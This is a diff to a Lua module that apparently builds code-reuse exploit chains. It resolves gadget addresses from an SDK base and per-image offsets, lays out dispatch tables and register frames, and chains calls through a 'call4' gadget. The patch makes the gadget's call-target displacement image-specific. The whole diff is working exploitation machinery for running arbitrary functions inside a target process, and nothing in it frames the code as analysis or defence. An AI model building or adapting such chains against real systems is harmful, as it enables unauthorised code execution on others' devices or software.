@@ -49,7 +49,8 @@ M.PAGE = 4096
 M.STEP = 0x140            -- bytes of register frame per step
 M.RESULT = 0x800          -- result array, one uint64 per step
 M.TABLE_STRIDE = 0x100    -- dispatch table per step
-M.CALL_TARGET = 0x80      -- within a table; call4 reads x8+0x70
+-- The call4 load displacement differs by image. The profile declares the
+-- complete table slot after its call4 bytes have been verified.
 M.SENTINEL = {0x76543210, 0xfedcba98}   -- lo, hi: "not stored yet"
 M.MAX_STEPS = 4096
 
@@ -118,6 +119,11 @@ function M.gadgets(ffi, info)
         if not ok then return nil, why end
         out[key] = info.sdk_base + info.off[key]
     end
+    local target = info.off.frame_call_target
+    if target ~= 0x78 and target ~= 0x80 then
+        return nil, "image declares no supported frame_call_target"
+    end
+    out.call_target = target
     -- memcpy is only needed for dynamic arguments, so its absence is not
     -- fatal here; build() refuses those calls specifically.
     if info.off.memcpy then
@@ -201,6 +207,9 @@ function M.build(opts)
     for _, key in ipairs(M.GADGET_KEYS) do
         assert(type(gadgets[key]) == "number", "missing gadget address: " .. key)
     end
+    local call_target = gadgets.call_target
+    assert(call_target == 0x78 or call_target == 0x80,
+           "missing or unsupported frame call target slot")
 
     local steps, logical, patches = expand(calls, gadgets.memcpy)
     assert(#steps <= M.MAX_STEPS, "too many steps for one frame")
@@ -261,11 +270,10 @@ function M.build(opts)
     for index, step in ipairs(steps) do
         local table_at = tables + (index - 1) * M.TABLE_STRIDE
         local sp = stack + (index - 1) * M.STEP
-        -- load_table does x8 = *table; call4 then fetches the target at
-        -- x8 + 0x70, so the table holds a pointer to itself + 0x10 and the
-        -- target sits 0x80 in.
+        -- load_table does x8 = *table. The byte-gated call4 fetches its
+        -- target at the image's declared displacement from x8.
         put(table_at, base + table_at + 0x10)
-        put(table_at + M.CALL_TARGET, step.fn)
+        put(table_at + call_target, step.fn)
         put(M.RESULT + (index - 1) * 8, M.SENTINEL)
 
         put(sp + M.SP.call4, gadgets.frame_call4)
